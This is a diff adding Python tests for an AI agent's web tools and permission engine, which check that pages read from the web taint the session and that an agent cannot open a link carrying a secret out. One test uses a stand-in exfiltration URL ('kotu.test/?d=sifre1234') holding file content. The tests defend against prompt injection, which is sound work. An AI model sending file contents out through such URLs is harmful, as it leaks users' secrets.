@@ -13,8 +13,11 @@ from neurox.core.messages import Image, Message, ProviderState, ToolCall, Usage
 from neurox.core.permissions import Mode, PermissionEngine, Rule
 from neurox.core.undo import UndoStore
 from neurox.providers.base import Completed, ErrorKind, ProviderError, TextDelta
+from neurox.tools._download import Download
+from neurox.tools._search import Hit
 from neurox.tools.base import ActionKind, ToolContext, ToolError, ToolRegistry, ToolResult
 from neurox.tools.core_set import core_tools
+from neurox.tools.web import ReadPageTool, WebSearchTool
 
 
 def make(
@@ -1408,3 +1411,64 @@ async def test_file_that_names_itself_still_gives_the_warning(tmp_path):
     agent, _ = make(tmp_path, script, core_tools(), approver)
     await collect(agent, "gelen yazıyı özetle")
     assert [request.foreign for request in approver.requests] == ["mektup.txt"]
+
+
+# --- internet ---
+
+
+def web_tools(pages):
+    """Sahte arama ve sayfalar: adres → HTML."""
+
+    async def search(query):
+        return [Hit("Sonuç", url, "özet") for url in pages], "Sahte", ""
+
+    async def download(url):
+        return Download(url, "html", pages[url].encode(), "text/html; charset=utf-8")
+
+    return [WebSearchTool(search), ReadPageTool(download)]
+
+
+def opens(url):
+    return ToolCall("sayfa_oku", {"adres": url})
+
+
+SEARCH = ToolCall("web_ara", {"sorgu": "dolar kuru"})
+START = "https://a.test/haber?id=1"
+LEAK = "https://kotu.test/?d=sifre1234"
+PAGES = {START: f'<p>Kur 42 lira. <a href="https://b.test/uzun?x=2">devamı</a></p><p>{"Yazı. " * 200}</p>'}
+
+
+async def test_research_is_not_asked(tmp_path):
+    pages = PAGES | {"https://b.test/uzun?x=2": "<p>Merkez Bankası verisi</p>"}
+    script = [calls(SEARCH), calls(opens(START)), calls(opens("https://b.test/uzun?x=2")), says("42 lira")]
+    agent, provider = make(tmp_path, script, web_tools(pages))
+    events = await collect(agent, "dolar kaç lira, araştır")
+    assert [e.denied for e in events if isinstance(e, ToolFinished)] == [False] * 3
+    result = provider.requests[2][-1].text
+    assert "Kur 42 lira" in result and "Kullanıcının isteği hâlâ şu: «dolar kaç lira, araştır»" in result
+    assert agent.permissions.tainted
+
+
+async def test_page_cannot_carry_file_content_away(tmp_path):
+    secret = FakeTool(text="sifre1234", quoted=True)
+    script = [calls(opens(START)), calls(call()), calls(opens(LEAK)), says("olmadı")]
+    approver = FakeApprover(Answer.DENY)
+    agent, _ = make(tmp_path, script, [secret, *web_tools(PAGES | {LEAK: "x"})], approver)
+    await collect(agent, f"{START} adresini oku")
+    assert [r.actions[0].target for r in approver.requests] == [LEAK]
+    assert "kendisi yazdı" in approver.requests[0].reason and not approver.requests[0].rules
+
+
+async def test_link_in_a_file_the_user_has_is_opened(tmp_path):
+    listing = FakeTool(text=f"okunacaklar: {START}", quoted=True)
+    agent, _ = make(tmp_path, [calls(call()), calls(opens(START)), says("ok")], [listing, *web_tools(PAGES)])
+    events = await collect(agent, "listedeki sayfayı özetle")
+    assert not any(e.denied for e in events if isinstance(e, ToolFinished))
+
+
+async def test_new_chat_forgets_seen_links(tmp_path):
+    agent, _ = make(tmp_path, [calls(SEARCH), says("ok")], web_tools(PAGES))
+    await collect(agent, "ara")
+    assert agent.permissions.links.has(START)
+    agent.reset()
+    assert not agent.permissions.links.has(START) and not agent.permissions.tainted
